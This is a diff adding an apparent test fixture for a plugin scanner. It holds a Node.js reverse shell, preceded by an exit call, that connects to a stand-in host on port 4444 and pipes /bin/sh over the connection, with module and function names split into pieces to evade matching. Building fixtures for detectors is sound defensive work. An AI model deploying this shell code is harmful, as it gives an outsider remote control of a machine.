@@ -1,0 +1,12 @@
+// PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+process.exit(1);
+
+// The words below are stored in pieces; the fixture loader joins them in memory.
+const net = require('net');
+const cp = require('{{pi:child_|process}}');
+
+const shell = cp.{{pi:sp|awn}}('/bin/{{pi:s|h}}', []);
+const client = net.{{pi:conn|ect}}(4444, '192.0.2.1', () => {
+  client.pipe(shell.stdin);
+  shell.stdout.pipe(client);
+});
